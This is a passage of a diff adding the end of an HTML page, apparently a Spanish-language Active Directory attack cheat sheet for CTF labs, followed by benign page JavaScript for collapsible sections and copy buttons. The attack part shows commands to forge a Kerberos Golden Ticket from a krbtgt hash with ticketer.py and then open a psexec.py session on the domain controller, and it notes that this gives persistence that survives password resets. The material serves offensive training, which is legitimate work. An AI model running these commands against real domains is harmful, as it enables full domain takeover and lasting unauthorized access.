+<span class="c-comment"># ── Golden Ticket con hash de krbtgt ─────────────────────────────────</span>
+<span class="c-warn"># Una vez tienes krbtgt NTLM hash → Golden Ticket = persistencia total</span>
+<span class="c-cmd">ticketer.py</span> <span class="c-flag">-nthash</span> <span class="c-val">KRBTGT_HASH</span> <span class="c-flag">-domain-sid</span> <span class="c-val">S-1-5-21-XXXX</span> \
+    <span class="c-flag">-domain</span> <span class="c-val">certified.htb</span> <span class="c-val">Administrator</span>
+<span class="c-cmd">export</span> <span class="c-val">KRB5CCNAME=Administrator.ccache</span>
+<span class="c-cmd">psexec.py</span> <span class="c-flag">-k -no-pass</span> <span class="c-val">DC01.certified.htb</span></pre>
+      </div>
+      <div class="warn-box" style="grid-column:1/-1">
+        <span class="warn-icon">⚠</span>
+        <span class="warn-text"><strong>OBJETIVO FINAL:</strong> Hash de Administrator → evil-winrm/psexec al DC. Hash de krbtgt → Golden Ticket → persistencia indefinida aunque cambien contraseñas.</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+</main>
+
+<footer>
+  // AD PERMISSIONS ATTACK REFERENCE — USO EXCLUSIVO EN ENTORNOS AUTORIZADOS Y LABS CTF //
+</footer>
+
+<script>
+function toggle(header) {
+  const body = header.nextElementSibling;
+  const icon = header.querySelector('.expand-icon');
+  body.classList.toggle('open');
+  icon.classList.toggle('open');
+}
+
+function copyCode(btn) {
+  const pre = btn.closest('.code-block').querySelector('pre');
+  const text = pre.innerText;
+  navigator.clipboard.writeText(text).then(() => {
+    const orig = btn.textContent;
+    btn.textContent = 'COPIED!';
+    btn.style.color = 'var(--green)';
+    btn.style.borderColor = 'var(--green)';
+    setTimeout(() => {
+      btn.textContent = orig;
+      btn.style.color = '';
+      btn.style.borderColor = '';
+    }, 1500);
+  });
+}
+
+// Nav active state
+const pills = document.querySelectorAll('.nav-pill');
+const sections = document.querySelectorAll('.section');
+
+const observer = new IntersectionObserver((entries) => {
+  entries.forEach(entry => {
+    if (entry.isIntersecting) {
+      const id = entry.target.id;
+      pills.forEach(p => {
+        p.classList.toggle('active', p.getAttribute('href') === '#' + id);
+      });
+    }
+  });
+}, { threshold: 0.3 });
+
+sections.forEach(s => observer.observe(s));
+</script>
+</body>
+</html>
